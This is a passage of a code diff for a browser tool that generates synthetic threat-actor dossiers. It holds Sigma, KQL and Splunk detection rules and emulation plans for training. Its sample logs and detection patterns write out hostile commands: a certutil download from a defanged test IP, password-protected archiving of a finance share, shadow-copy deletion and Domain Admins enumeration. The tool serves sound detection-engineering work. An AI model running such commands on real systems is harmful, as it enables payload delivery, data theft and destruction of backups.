+   log:"Sysmon EID10 ProcessAccess | Host: FIN-WKS-04 | SourceImage: ...\\Temp\\upd.exe | TargetImage: C:\\Windows\\System32\\lsass.exe | GrantedAccess: 0x1410"},
+ "T1558.003":{src:["tgs"],lvl:"medium",pyr:"TTP",
+   ls:"    product: windows\n    service: security",
+   det:"    selection:\n        EventID: 4769\n        TicketEncryptionType: '0x17'\n        TicketOptions: '0x40810000'\n    filter:\n        ServiceName|endswith: '$'",
+   cond:"selection and not filter",
+   fp:["Legacy apps requesting RC4 tickets — baseline service accounts"],
+   kql:"SecurityEvent\n| where EventID == 4769 and TicketEncryptionType == '0x17'\n| where ServiceName !endswith '$'",
+   spl:"index=wineventlog EventCode=4769 Ticket_Encryption_Type=0x17 NOT Service_Name=\"*$\"\n| stats count by Account_Name,Service_Name",
+   log:"Security EID4769 | Host: FIN-DC-01 | Account: CORP\\j.doe | Service: MSSQLSvc/db01 | EncType: 0x17 (RC4)"},
+ "T1087":{src:["proc","edr"],lvl:"low",pyr:"TTP",
+   ls:"    product: windows\n    category: process_creation",
+   det:"    selection:\n        Image|endswith:\n            - '\\\\net.exe'\n            - '\\\\net1.exe'\n        CommandLine|contains:\n            - 'group \"Domain Admins\"'\n            - 'user /domain'",
+   cond:"selection",
+   fp:["Helpdesk / IT enumeration — high baseline; correlate with other stages"],
+   kql:"DeviceProcessEvents\n| where FileName in~ ('net.exe','net1.exe')\n| where ProcessCommandLine has_any ('group \\\"Domain Admins\\\"','user /domain')",
+   spl:"index=sysmon EventCode=1 Image=\"*\\\\net.exe\" CommandLine=\"*group \\\"Domain Admins\\\"*\"\n| table _time,Computer,User,CommandLine",
+   log:"Sysmon EID1 | Host: FIN-WKS-04 | User: CORP\\j.doe | CommandLine: net group \"Domain Admins\" /domain"},
+ "T1021.001":{src:["logon"],lvl:"medium",pyr:"TTP",
+   ls:"    product: windows\n    service: security",
+   det:"    selection:\n        EventID: 4624\n        LogonType: 10\n    filter:\n        IpAddress|startswith: '10.'",
+   cond:"selection and not filter",
+   fp:["Legitimate remote admin over RDP — baseline jump hosts & admin accounts"],
+   kql:"SecurityEvent\n| where EventID == 4624 and LogonType == 10\n| summarize count() by Account,IpAddress,Computer",
+   spl:"index=wineventlog EventCode=4624 Logon_Type=10\n| stats count by Account_Name,Source_Network_Address,Computer",
+   log:"Security EID4624 | Host: FIN-SRV-02 | LogonType: 10 (RemoteInteractive) | Account: CORP\\j.doe | Source: 10.4.2.9"},
+ "T1550.002":{src:["logon","edr"],lvl:"high",pyr:"TTP",
+   ls:"    product: windows\n    service: security",
+   det:"    selection:\n        EventID: 4624\n        LogonType: 3\n        AuthenticationPackageName: 'NTLM'\n        LogonProcessName: 'seclogo'",
+   cond:"selection",
+   fp:["Some legacy NTLM apps — reduce NTLM, baseline remaining sources"],
+   kql:"SecurityEvent\n| where EventID == 4624 and LogonType == 3 and AuthenticationPackageName == 'NTLM'\n| where LogonProcessName == 'seclogo'",
+   spl:"index=wineventlog EventCode=4624 Logon_Type=3 Authentication_Package=NTLM Logon_Process=seclogo\n| stats count by Account_Name,Workstation_Name",
+   log:"Security EID4624 | Host: FIN-SRV-05 | LogonType: 3 | AuthPkg: NTLM | Process: seclogo | Account: CORP\\svc_sql"},
+ "T1560":{src:["proc","filecreate"],lvl:"medium",pyr:"TTP",
+   ls:"    product: windows\n    category: process_creation",
+   det:"    selection:\n        Image|endswith:\n            - '\\\\7z.exe'\n            - '\\\\rar.exe'\n            - '\\\\winrar.exe'\n        CommandLine|contains: ' a '\n    selection_pw:\n        CommandLine|contains: '-p'",
+   cond:"selection and selection_pw",
+   fp:["Legitimate backup/archiving jobs — baseline scheduled archivers"],
+   kql:"DeviceProcessEvents\n| where FileName in~ ('7z.exe','rar.exe','winrar.exe')\n| where ProcessCommandLine has ' a ' and ProcessCommandLine has '-p'",
+   spl:"index=sysmon EventCode=1 (Image=\"*\\\\7z.exe\" OR Image=\"*\\\\rar.exe\") CommandLine=\"* a *\" CommandLine=\"*-p*\"\n| table _time,Computer,User,CommandLine",
+   log:"Sysmon EID1 | Host: FIN-WKS-04 | User: CORP\\j.doe | CommandLine: 7z.exe a -pR3dact3d C:\\Users\\Public\\x.7z \\\\fs01\\finance\\"},
+ "T1071.004":{src:["dns","nsm"],lvl:"medium",pyr:"Artifact",
+   ls:"    category: dns_query",
+   det:"    selection:\n        QueryName|re: '([a-z0-9]{25,})\\\\.'",
+   cond:"selection | count() by src_host > 50",
+   fp:["CDNs and telemetry beacons use long/frequent DNS — baseline known domains"],
+   kql:"DeviceNetworkEvents\n| where ActionType == 'DnsQuery'\n| where strlen(tostring(RemoteUrl)) > 40\n| summarize q=count() by DeviceName, bin(Timestamp, 10m)\n| where q > 50",
+   spl:"index=dns\n| eval qlen=len(query)\n| where qlen>40\n| bin _time span=10m\n| stats count by src_ip,_time\n| where count>50",
+   log:"Zeek dns | src: 10.4.2.9 | query: a7f3k9x2mq8v1c4b6n0z5t.cdn-sync[.]example | qtype: TXT | len: 46"},
+ "T1105":{src:["proc","netcon"],lvl:"medium",pyr:"TTP",
+   ls:"    product: windows\n    category: process_creation",
+   det:"    selection:\n        Image|endswith:\n            - '\\\\certutil.exe'\n            - '\\\\bitsadmin.exe'\n            - '\\\\curl.exe'\n        CommandLine|contains:\n            - 'urlcache'\n            - '/transfer'\n            - 'http'",
+   cond:"selection",
+   fp:["Admins using certutil/curl legitimately — baseline update workflows"],
+   kql:"DeviceProcessEvents\n| where FileName in~ ('certutil.exe','bitsadmin.exe','curl.exe')\n| where ProcessCommandLine has_any ('urlcache','/transfer','http')",
+   spl:"index=sysmon EventCode=1 (Image=\"*\\\\certutil.exe\" OR Image=\"*\\\\bitsadmin.exe\") CommandLine=\"*http*\"\n| table _time,Computer,User,CommandLine",
+   log:"Sysmon EID1 | Host: FIN-WKS-04 | CommandLine: certutil -urlcache -f hxxp://198.51.100.7/b.exe C:\\Users\\Public\\b.exe"},
+ "T1567.002":{src:["proxy","nsm"],lvl:"medium",pyr:"Artifact",
+   ls:"    category: proxy",
+   det:"    selection:\n        c-uri-host|contains:\n            - 'rclone'\n            - 'storage.googleapis'\n            - 'mega.nz'\n        cs-method: 'PUT'",
+   cond:"selection | sum(sc-bytes) by src_host > 500000000",
+   fp:["Sanctioned cloud backup — baseline approved storage tenants"],
+   kql:"NetworkCommunicationEvents\n| where RemoteUrl has_any ('storage.googleapis','mega.nz')\n| summarize bytes=sum(SentBytes) by DeviceName\n| where bytes > 500000000",
+   spl:"index=proxy method=PUT (dest_host=\"*mega.nz*\" OR dest_host=\"*storage.googleapis*\")\n| stats sum(bytes_out) as out by src_ip\n| where out>500000000",
+   log:"Proxy | src: 10.4.2.9 | method: PUT | host: storage.googleapis[.]example | bytes_out: 812334102 | ua: rclone/v1.65"},
+ "T1041":{src:["nsm","netflow","edr"],lvl:"medium",pyr:"Artifact",
+   ls:"    category: firewall",
+   det:"    selection:\n        direction: outbound",
+   cond:"selection | sum(bytes_out) by src_host,dest_host > 250000000",
+   fp:["Large legitimate transfers (backups, media) — baseline high-volume flows"],
+   kql:"DeviceNetworkEvents\n| summarize out=sum(SentBytes) by DeviceName,RemoteIP\n| where out > 250000000",
+   spl:"index=firewall action=allowed direction=outbound\n| stats sum(bytes_out) as out by src_ip,dest_ip\n| where out>250000000",
+   log:"Firewall | src: 10.4.2.9 | dest: 192.0.2.55 | proto: tcp/443 | bytes_out: 341220885 | dur: 1840s"},
+ "T1486":{src:["fim","proc","edr"],lvl:"critical",pyr:"Tool",
+   ls:"    product: windows\n    category: file_event",
+   det:"    selection:\n        TargetFilename|endswith:\n            - '.locked'\n            - '.crypt'\n            - '.enc'\n    note_file:\n        TargetFilename|contains: 'README'",
+   cond:"selection | count() by host > 200 or note_file",
+   fp:["Bulk legitimate re-encryption is rare — investigate all high-volume matches"],
+   kql:"DeviceFileEvents\n| where FileName endswith '.locked' or FileName endswith '.crypt'\n| summarize c=count() by DeviceName, bin(Timestamp,5m)\n| where c > 200",
+   spl:"index=sysmon EventCode=11 (TargetFilename=\"*.locked\" OR TargetFilename=\"*.crypt\")\n| bin _time span=5m\n| stats count by Computer,_time\n| where count>200",
+   log:"Sysmon EID11 FileCreate | Host: FIN-FS-01 | TargetFilename: \\\\fs01\\finance\\budget.xlsx.locked | (1,284 similar in 5m)"},
+ "T1490":{src:["proc"],lvl:"high",pyr:"TTP",
+   ls:"    product: windows\n    category: process_creation",
+   det:"    selection:\n        CommandLine|contains:\n            - 'vssadmin delete shadows'\n            - 'wbadmin delete catalog'\n            - 'bcdedit /set recoveryenabled no'\n            - 'wmic shadowcopy delete'",
+   cond:"selection",
+   fp:["Almost never legitimate on endpoints — treat as high fidelity"],
+   kql:"DeviceProcessEvents\n| where ProcessCommandLine has_any ('vssadmin delete shadows','wbadmin delete catalog','bcdedit /set recoveryenabled no')",
+   spl:"index=sysmon EventCode=1 (CommandLine=\"*vssadmin delete shadows*\" OR CommandLine=\"*wbadmin delete catalog*\")\n| table _time,Computer,User,CommandLine",
+   log:"Sysmon EID1 | Host: FIN-SRV-02 | User: CORP\\adm | CommandLine: vssadmin.exe delete shadows /all /quiet"},
+};
+function detProfile(t){return DET[t.id]||DET[t.id.split('.')[0]]||null;}
+function techScore(t){const p=detProfile(t);const keys=p?p.src:(TAC_SRC[t.tacticId]||["edr"]);const w=Math.max(...keys.map(k=>(SRC[k]||{w:.4}).w));return {w,authored:!!p,score:Math.round((p?w:w*0.4)*100),keys};}
+function buildSigma(t){
+  const p=detProfile(t);if(!p)return null;
+  return `title: "${t.nm.replace(/"/g,'')} activity (${t.id}) [SIMULATED-TRAINING]"
+id: ${uuidFrom((CURRENT?CURRENT.seedStr:'s')+'|'+t.id)}
+status: experimental
+description: "Training detection for behavior consistent with ${t.nm.replace(/"/g,'')} (${t.id}). Synthetic content, validate and tune before production use."
+references:
+    - ${attackURL(t.id)}
+author: WETKOALA Emulation Console (synthetic)
+date: 2025/01/01
+tags:
+    - attack.${t.tacticId.replace(/-/g,'_')}
+    - attack.${t.id.toLowerCase()}
+logsource:
+${p.ls}
+detection:
+${p.det}
+    condition: ${p.cond}
+falsepositives:
+${p.fp.map(f=>'    - '+f).join('\n')}
+level: ${p.lvl}`;
+}
+
+/* ============ Generation ============ */
+let CURRENT=null;
+
+function build(){
+  const seedInput=document.getElementById('seed').value.trim();
+  const rawSeed=seedInput || (Date.now().toString(36)+Math.floor(Math.random()*1e6).toString(36));
+  // restrict to a safe charset: keeps the seed shareable/readable and prevents it from
+  // breaking the structure of exported YAML/Markdown/CSV files downstream
+  const seedStr=(rawSeed.replace(/[^A-Za-z0-9_-]/g,'').slice(0,64)) || 'seed';
+  const seed=xmur3(seedStr)();
+  RND=mulberry32(seed);
+  const seedUsedEl=document.getElementById('seedUsed');
+  if(seedUsedEl) seedUsedEl.textContent='Seed used: '+seedStr;
+
+  // resolve controls
+  let motiveKey=document.getElementById('motive').value;
+  if(motiveKey==='auto') motiveKey=pick(Object.keys(MOTIVES));
+  const M=MOTIVES[motiveKey];
+
+  let soph=document.getElementById('soph').value;
+  soph = soph==='auto' ? ri(2,5) : parseInt(soph);
+
+  let region=document.getElementById('region').value;
+  if(region==='auto') region=pick(REGIONS);
+
+  // identity
+  const codename=pick(ADJ)+" "+pick(ANIM);
+  const desig="APT-C-"+ri(200,899);
+  const aliases=[];
+  aliases.push("STORM-"+ri(1000,4999));
+  aliases.push("UNC"+ri(2000,6999));
+  if(chance(.6)) aliases.push("TA"+ri(400,899));
+  if(chance(.4)) aliases.push("Cluster-"+pick(GREEK));
+
+  const firstSeen = ri(2015,2024)+"-Q"+ri(1,4);
+  const confidence = ["Low","Moderate","Moderate","High","High"][Math.min(soph,5)-1] || "Moderate";
+  const confPct = {Low:38,Moderate:64,High:87}[confidence];
+
+  // targeting
+  const sectors=pickN(M.sectors, ri(4,6)).map(s=>({name:s,weight:ri(45,100)})).sort((a,b)=>b.weight-a.weight);
+  let regions=[region];
+  const extra=REGIONS.filter(r=>r!==region);
+  pickN(extra,ri(1,3)).forEach(r=>regions.push(r));
+
+  // technique selection — breadth scales with sophistication
+  const perTactic = soph>=5?3 : soph>=4?3 : soph>=3?2 : 2;
+  const usedByTactic={};
+  const flat=[];
+  TACTICS.forEach(t=>{
+    // Impact tactic biased by motivation
+    let pool=t.T;
+    if(t.id==='impact'){
+      const biased=t.T.filter(x=>M.impactBias.includes(x.tag));
+      const rest=t.T.filter(x=>!M.impactBias.includes(x.tag));
+      pool=[...biased, ...rest];
+    }
+    const take = t.id==='impact' ? Math.min(ri(1,2),pool.length)
+               : t.id==='reconnaissance'||t.id==='resource-development' ? Math.min(ri(1,2),pool.length)
+               : Math.min(perTactic + (chance(.3)?1:0), pool.length);
+    const chosen = (t.id==='impact' ? pool.slice(0,take) : pickN(pool,take)).map(x=>({...x,tactic:t.nm,tacticId:t.id}));
+    usedByTactic[t.id]=chosen;
+    chosen.forEach(x=>flat.push(x));
+  });
+
+  // emulation plan: ordered subset across the chain
+  const planOrder=["initial-access","execution","persistence","privilege-escalation","defense-evasion","credential-access","discovery","lateral-movement","collection","command-and-control","exfiltration","impact"];
+  const plan=[];
+  planOrder.forEach(tid=>{
+    const arr=usedByTactic[tid]; if(arr&&arr.length){plan.push({tactic:TACTICS.find(t=>t.id===tid).nm, tech:arr[0], tacticId:tid});}
+  });
+
+  // arsenal
+  const nCustom = soph>=4?ri(2,3):ri(1,2);
+  const custom=[];
+  const usedNames=new Set();
+  while(custom.length<nCustom){
+    const nm=pick(TOOL_ADJ)+pick(TOOL_N);
+    if(usedNames.has(nm))continue; usedNames.add(nm);
+    const kind=pick(CUSTOM_KINDS);
+    custom.push({n:nm,kind:kind.k,tag:kind.tag});
+  }
+  const dual=pickN(DUAL, soph>=4?ri(4,5):ri(3,4));
+
+  // infrastructure / IOCs (defanged, RFC5737 test nets, .example)
+  const tlds=["example","test","invalid"];
+  const words=["cdn","update","mail","sync","secure","cloud","api","vault","report","portal","assets","gateway"];
+  function domain(){return pick(words)+"-"+pick(words)+ (chance(.5)?ri(2,99):"") +"[.]"+pick(tlds);}
+  const testNets=["192.0.2.","198.51.100.","203.0.113."];
+  function ip(){return pick(testNets)+ri(2,254);}
+  function sha(){const h="0123456789abcdef";let s="";for(let i=0;i<64;i++)s+=h[Math.floor(RND()*16)];return s;}
+  const iocs=[];
+  const nDom=ri(2,3), nIp=ri(2,3), nH=ri(2,3);
+  for(let i=0;i<nDom;i++) iocs.push({t:"C2 Domain",v:domain(),c:"val-c"});
+  for(let i=0;i<nIp;i++) iocs.push({t:"C2 IP",v:ip(),c:"val-c"});
+  for(let i=0;i<nH;i++) iocs.push({t:"SHA-256",v:sha(),c:""});
+  // infra graph nodes
+  const redirs=ri(2,3), c2s=ri(2,3);
+
+  const playbook=playbookFor(motiveKey);
+  // stable Caldera ability UUIDs, one per emulation-plan step (seeded → reproducible)
+  const abilityIds=plan.map(()=>uuid());
+  const profileId=uuid();
+
+  CURRENT={seedStr,motiveKey,M,soph,region,codename,desig,aliases,firstSeen,confidence,confPct,
+    sectors,regions,usedByTactic,flat,plan,custom,dual,iocs,redirs,c2s,
+    playbook,abilityIds,profileId,severity:M.severity};
+
+  render(CURRENT);
+}
+
+/* ============ Render ============ */
+const SEV_COLOR={CRITICAL:"var(--ember)",HIGH:"var(--amber)",MEDIUM:"var(--cyan)"};
+
+function ringSVG(pct,color){
+  const r=24,c=2*Math.PI*r,off=c*(1-pct/100);
+  return `<svg class="ring" viewBox="0 0 58 58"><circle cx="29" cy="29" r="24" fill="none" stroke="var(--line)" stroke-width="6"/>
+    <circle cx="29" cy="29" r="24" fill="none" stroke="${color}" stroke-width="6" stroke-linecap="round"
+      stroke-dasharray="${c}" stroke-dashoffset="${off}" transform="rotate(-90 29 29)"/>
+    <text x="29" y="33" text-anchor="middle" font-family="var(--mono)" font-size="13" font-weight="600" fill="var(--text)">${pct}</text></svg>`;
+}
+
+function infraGraph(d){
+  const W=760,H=250, cx=90, cy=H/2;
+  let s=`<svg viewBox="0 0 ${W} ${H}" role="img" aria-label="Command and control infrastructure graph">`;
+  const col={actor:"#F5A623",redir:"#4FD1E0",c2:"#FF5C4D",victim:"#3FC08A"};
+  const redirX=300, c2X=520, vicX=690;
+  const redY=[], c2Y=[];
+  for(let i=0;i<d.redirs;i++)redY.push(40+(H-80)*(d.redirs===1?.5:i/(d.redirs-1)));
+  for(let i=0;i<d.c2s;i++)c2Y.push(40+(H-80)*(d.c2s===1?.5:i/(d.c2s-1)));
+  const vicY=[cy-45,cy,cy+45];
+  // links
+  const line=(x1,y1,x2,y2,c)=>`<line x1="${x1}" y1="${y1}" x2="${x2}" y2="${y2}" stroke="${c}" stroke-width="1.2" stroke-opacity=".45"/>`;
+  redY.forEach(y=>s+=line(cx+16,cy,redirX,y,col.redir));
+  redY.forEach(y=>c2Y.forEach(cyy=>s+=line(redirX,y,c2X,cyy,col.c2)));
+  c2Y.forEach(y=>vicY.forEach(vy=>s+=line(c2X,y,vicX,vy,col.victim)));
+  const node=(x,y,r,c,label,sub)=>`<g><circle cx="${x}" cy="${y}" r="${r}" fill="${c}" fill-opacity=".14" stroke="${c}" stroke-width="1.5"/>
+    <circle cx="${x}" cy="${y}" r="3" fill="${c}"/>
+    <text x="${x}" y="${y-r-7}" text-anchor="middle" font-family="var(--mono)" font-size="9" fill="${c}" letter-spacing="1">${label}</text>
+    ${sub?`<text x="${x}" y="${y+r+15}" text-anchor="middle" font-family="var(--mono)" font-size="8" fill="var(--faint)">${sub}</text>`:""}</g>`;
+  s+=node(cx,cy,16,col.actor,"ACTOR",d.codename.split(" ")[0]);
+  redY.forEach((y,i)=>s+=node(redirX,y,11,col.redir,"REDIRECTOR","T"+(i+1)));
+  c2Y.forEach((y,i)=>s+=node(c2X,y,12,col.c2,"C2 NODE","tier-"+(i+1)));
+  vicY.forEach((y,i)=>s+=node(vicX,y,9,col.victim,i===1?"VICTIM":"",""));
+  s+=`</svg>`;
+  return s;
+}
+
+function render(d){
+  document.getElementById('empty').style.display='none';
+  const c=document.getElementById('content');
+  c.style.display='block';
+  document.getElementById('dossier').classList.add('show');
+  document.getElementById('stStamp').textContent='DOSSIER '+d.desig+' · SEED '+d.seedStr.toUpperCase();
+
+  const sevC=SEV_COLOR[d.severity];
+  const aliasChips=d.aliases.map(a=>`<span class="chip k">${a}</span>`).join('');
+
+  // matrix
+  let matrix='';
+  TACTICS.forEach(t=>{
+    const used=d.usedByTactic[t.id]||[];
+    matrix+=`<div class="mcol"><div class="th">${t.nm}<b>${used.length} technique${used.length!==1?'s':''}</b></div>`;
+    used.forEach(x=>{
+      const atom=hasAtomic(x.id)?`<a class="atom" href="${atomicURL(x.id)}" target="_blank" rel="noopener" title="Atomic Red Team tests">⚛ atomic</a>`:`<span class="atom none">no atomic</span>`;
+      matrix+=`<div class="tech ${t.id==='impact'?'used':''}" title="${x.d.replace(/"/g,'')}">
+        <a class="tid" href="${attackURL(x.id)}" target="_blank" rel="noopener">${x.id} ↗</a>
+        <div class="tnm">${x.nm}</div>${atom}</div>`;
+    });
+    matrix+=`</div>`;
+  });
+
+  // plan
+  let plan='';
+  d.plan.forEach((p,i)=>{
+    const ref=hasAtomic(p.tech.id)
+      ? `<a class="steplink" href="${atomicURL(p.tech.id)}" target="_blank" rel="noopener">⚛ Atomic test</a>`
+      : `<span class="steplink off">no atomic</span>`;
+    plan+=`<div class="step"><div class="num">${String(i+1).padStart(2,'0')}</div>
+      <div class="body"><div class="phase">${p.tactic}</div>
+      <div class="act">${p.tech.nm}</div>
+      <div class="det">${p.tech.d} <a class="tcode" href="${attackURL(p.tech.id)}" target="_blank" rel="noopener">${p.tech.id} ↗</a> ${ref}</div></div></div>`;
+  });
+
+  // objective playbook
+  const pb=d.playbook;
+  const pbHTML=pb.phases.map((ph,i)=>{
+    const ttps=ph.ttp.map(id=>`<a class="pbttp" href="${attackURL(id)}" target="_blank" rel="noopener">${id}</a>`).join('');
+    return `<div class="phase-card">
+      <div class="ph-h"><span class="ph-n">${String(i+1).padStart(2,'0')}</span><span class="ph-nm">${ph.n}</span></div>
+      <div class="ph-b">${ph.b}</div>
+      <div class="ph-ttps">${ttps}</div>
+      <div class="ph-line det"><span class="k">Detect</span><span>${ph.det}</span></div>
+      <div class="ph-line mit"><span class="k">Mitigate</span><span>${ph.mit.join(' · ')}</span></div>
+    </div>`;
+  }).join('');
+
+  // arsenal
+  let arsenal='';
+  d.custom.forEach(t=>{
+    arsenal+=`<div class="tool"><div class="ti" style="color:var(--violet)">EXE</div>
+      <div style="flex:1"><div class="tn">${t.n} <small>${t.tag}</small></div><div class="tc">${t.kind}</div></div>
+      <span class="pill custom">Custom</span></div>`;
+  });
+  d.dual.forEach(t=>{
+    arsenal+=`<div class="tool"><div class="ti" style="color:var(--cyan)">SYS</div>
+      <div style="flex:1"><div class="tn">${t.n}</div><div class="tc">${t.c}</div></div>
+      <span class="pill dual">Dual-use</span></div>`;
+  });
+
+  // iocs
+  let iocRows='';
+  d.iocs.forEach(x=>{iocRows+=`<tr><td class="ty">${x.t}</td><td class="${x.c}">${x.v}</td></tr>`;});
+
+  // sectors
+  let sectorBars=d.sectors.map(s=>`<div class="bar"><div class="bl"><span>${s.name}</span><b>${s.weight}%</b></div>
+    <div class="bt"><div class="bf" style="width:0" data-w="${s.weight}"></div></div></div>`).join('');
+  let geoChips=d.regions.map(r=>`<span class="g">◈ ${r}</span>`).join('');
+
+  // detection (dedup by id)
+  const seen=new Set();const detItems=[];
+  d.plan.concat(d.flat).forEach(o=>{const t=o.tech||o; if(!seen.has(t.id)){seen.add(t.id);detItems.push(t);}});
+  let detection=detItems.slice(0,10).map(t=>`<div class="dt">
+    <div class="dh"><span class="tid">${t.id}</span><span class="tnm">${t.nm}</span></div>
+    <div class="dl"><span class="k det">Detect</span><span class="v">${t.det}</span>
+    <span class="k mit">Mitigate</span><span class="v">${(t.mit||[]).map(m=>`<b>${m}</b>`).join(' · ')}</span></div></div>`).join('');
+
+  // narrative
+  const primarySector=d.sectors[0].name.replace(/&amp;/g,'&');
+  const initial=(d.usedByTactic['initial-access'][0]||{}).nm||'phishing';
+  const impact=(d.usedByTactic['impact'][0]||{}).nm||'collection';
+  const c2tech=(d.usedByTactic['command-and-control'][0]||{}).nm||'HTTPS C2';
+  const report=
+`<span class="hd">═══ THREAT INTELLIGENCE ASSESSMENT ═══</span>
+
+<span class="hd">SUBJECT:</span>  ${d.codename} (${d.desig})
+<span class="hd">CLASS:</span>    ${d.M.name} · Tier ${d.soph} ${SOPH_LABEL[d.soph]}
+<span class="hd">CONF:</span>     ${d.confidence} · First observed ${d.firstSeen}
+
+<span class="hd">SUMMARY</span>
+${d.codename} is a ${SOPH_LABEL[d.soph].toLowerCase()}-tier adversary assessed to conduct ${d.M.goalTxt}. Activity is attributed with ${d.confidence.toLowerCase()} confidence to a ${d.M.sponsor.toLowerCase()}. Operations concentrate against the <span class="tk">${primarySector}</span> sector across ${d.regions.slice(0,2).join(' and ')}.
+
+<span class="hd">TRADECRAFT</span>
+Intrusions typically begin with <span class="tk">${initial}</span> for initial access, followed by living-off-the-land execution and staged tooling delivery. The actor maintains command and control via <span class="tk">${c2tech}</span> routed through tiered redirector infrastructure. Post-compromise objectives culminate in <span class="tk">${impact}</span>.
+
+<span class="hd">ARSENAL</span>
+Custom capabilities observed: ${d.custom.map(x=>x.n).join(', ')}. The actor also abuses dual-use tooling including ${d.dual.slice(0,3).map(x=>x.n).join(', ')}.
+
+<span class="hd">ASSESSMENT</span>
+The consistent targeting pattern and ${d.soph>=4?'bespoke':'commodity-forward'} toolset indicate a ${d.soph>=4?'well-resourced, operationally mature':'developing but capable'} team. Defenders in affected sectors should prioritize the detection guidance in this dossier and exercise the emulation plan against production telemetry.
+
+<span class="hd">— END OF ASSESSMENT · SIMULATED —</span>`;
+
+  // ---------- Detection Engineering views ----------
+  function esc(s){return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');}
+
+  // coverage per tactic
+  const tacCov=TACTICS.map(t=>({nm:t.nm,id:t.id,techs:d.usedByTactic[t.id]||[]})).filter(x=>x.techs.length);
+  let allScores=[];
+  const covBars=tacCov.map(t=>{
+    const sc=t.techs.map(x=>techScore(x).score);
+    const avg=Math.round(sc.reduce((a,b)=>a+b,0)/sc.length);
+    allScores.push(...sc);
+    const col=avg>=70?'var(--jade)':avg>=45?'var(--amber)':'var(--ember)';
+    return `<div class="bar"><div class="bl"><span>${t.nm}</span><b>${avg}%</b></div>
+      <div class="bt"><div class="bf" style="width:0;background:${col}" data-w="${avg}"></div></div></div>`;
+  }).join('');
+  const overall=Math.round(allScores.reduce((a,b)=>a+b,0)/allScores.length);
+  const gaps=d.flat.filter(t=>{const s=techScore(t);return !s.authored||s.score<45;});
+  const gapList=pickN(gaps,Math.min(4,gaps.length)).map(t=>{
+    const s=techScore(t);
+    return `<li><b>${t.id}</b> ${t.nm} <span>${!s.authored?'no packaged rule':'requires advanced telemetry'}</span></li>`;
+  }).join('') || '<li style="color:var(--jade)">Baseline telemetry covers the mapped techniques well.</li>';
+
+  // Pyramid of Pain
+  const nH=d.iocs.filter(x=>x.t==='SHA-256').length;
+  const nIp=d.iocs.filter(x=>x.t.indexOf('IP')>-1).length;
+  const nDom=d.iocs.filter(x=>x.t.indexOf('Domain')>-1).length;
+  const pyrArt=d.flat.filter(t=>(detProfile(t)||{}).pyr==='Artifact').length;
+  const pyrTool=d.custom.length+d.dual.length;
+  const pyrTTP=d.flat.filter(t=>!detProfile(t)||detProfile(t).pyr==='TTP').length;
+  const pyr=[
+    {t:"TTPs",c:pyrTTP,pain:"Tough!",w:38,col:"var(--jade)"},
+    {t:"Tools",c:pyrTool,pain:"Challenging",w:52,col:"#7fd0a0"},
+    {t:"Network / Host Artifacts",c:pyrArt,pain:"Annoying",w:66,col:"var(--amber)"},
+    {t:"Domain Names",c:nDom,pain:"Simple",w:80,col:"#ff9a5c"},
+    {t:"IP Addresses",c:nIp,pain:"Easy",w:90,col:"#ff7a5c"},
+    {t:"Hash Values",c:nH,pain:"Trivial",w:100,col:"var(--ember)"},
+  ];
+  const pyrHTML=pyr.map(p=>`<div class="ptier" style="width:${p.w}%;background:linear-gradient(90deg,${p.col}22,${p.col}0d);border-color:${p.col}66">
+    <span class="pt-l">${p.t}</span>
+    <span class="pt-r"><b style="color:${p.col}">${p.c}</b> · ${p.pain}</span></div>`).join('');
+
+  // Detection Lab (per emulation step)
+  const lab=d.plan.map((p,i)=>{
+    const t=p.tech,prof=detProfile(t),sc=techScore(t);
+    const col=sc.score>=70?'var(--jade)':sc.score>=45?'var(--amber)':'var(--ember)';
+    const srcKeys=prof?prof.src:sc.keys;
+    const sources=srcKeys.map(k=>`<li>${SRC[k]?SRC[k].n:k}</li>`).join('');
+    const head=`<summary><span class="lab-dot" style="background:${col}"></span>
+      <span class="lab-id">${t.id}</span><span class="lab-nm">${t.nm}</span>
+      <span class="lab-tac">${p.tactic}</span><span class="lab-cov" style="color:${col}">${sc.score}%</span></summary>`;
+    if(prof){
+      const sigma=buildSigma(t);
+      return `<details class="lab">${head}<div class="lab-body">
+        <div class="lab-sec"><span class="k">Required telemetry</span><ul class="srclist">${sources}</ul></div>
+        <div class="lab-sec"><span class="k">Synthetic telemetry — this event fires the rule</span><div class="logsample">${esc(prof.log)}</div></div>
+        <div class="labtabs">
+          <input type="radio" id="ts${i}" name="tab${i}" checked><label for="ts${i}">Sigma</label>
+          <input type="radio" id="tk${i}" name="tab${i}"><label for="tk${i}">KQL / Defender</label>
+          <input type="radio" id="tp${i}" name="tab${i}"><label for="tp${i}">Splunk SPL</label>
+          <pre class="pane">${esc(sigma)}</pre>
+          <pre class="pane">${esc(prof.kql)}</pre>
+          <pre class="pane">${esc(prof.spl)}</pre>
+        </div>
+        ${hasAtomic(t.id)?`<div class="lab-val">Close the loop: run <code>Invoke-AtomicTest ${t.id}</code> in a lab, confirm the rule fires, then tune false positives.</div>`:''}
+      </div></details>`;
+    }
+    return `<details class="lab">${head}<div class="lab-body">
+      <div class="lab-sec"><span class="k">Suggested telemetry</span><ul class="srclist">${sources}</ul></div>
+      <div class="lab-sec"><span class="k">Detection strategy</span><div class="strategy">${t.d} ${t.det}</div></div>
+      <div class="lab-note">No packaged rule shipped for this technique — a good exercise: author your own Sigma, then validate with ${hasAtomic(t.id)?`<code>Invoke-AtomicTest ${t.id}</code>`:'a vetted test'}.</div>
+    </div></details>`;
+  }).join('');
+
+  c.innerHTML=`
+  <div class="casefile">
+    <div class="cf-top">
+      <div>
+        <span class="desig" style="display:block;font-family:var(--mono);font-size:12px;letter-spacing:3px;color:var(--amber);text-transform:uppercase;margin-bottom:10px">${d.desig} · SYNTHETIC ADVERSARY DOSSIER</span>
+        <h1 class="codename">${d.codename}</h1>
+        <div class="aliases"><span class="chip">aka</span>${aliasChips}</div>
+      </div>
+      <div class="cf-meta">
+        <div><span class="sev-tag" style="background:${sevC}22;color:${sevC};border:1px solid ${sevC}55">${d.severity} SEVERITY</span></div>
+        <div>Motivation: <b>${d.M.name}</b></div>
+        <div>Sponsor: <b>${d.M.sponsor}</b></div>
+        <div>First seen: <b>${d.firstSeen}</b></div>
+      </div>
+    </div>
+    <div class="gauges">
+      <div class="gauge">${ringSVG(d.soph*20,sevC)}<div class="gtxt"><div class="lbl">Sophistication</div><div class="val">Tier ${d.soph}<small>${SOPH_LABEL[d.soph]}</small></div></div></div>
+      <div class="gauge">${ringSVG(d.confPct,'var(--cyan)')}<div class="gtxt"><div class="lbl">Attribution Conf.</div><div class="val">${d.confidence}</div></div></div>
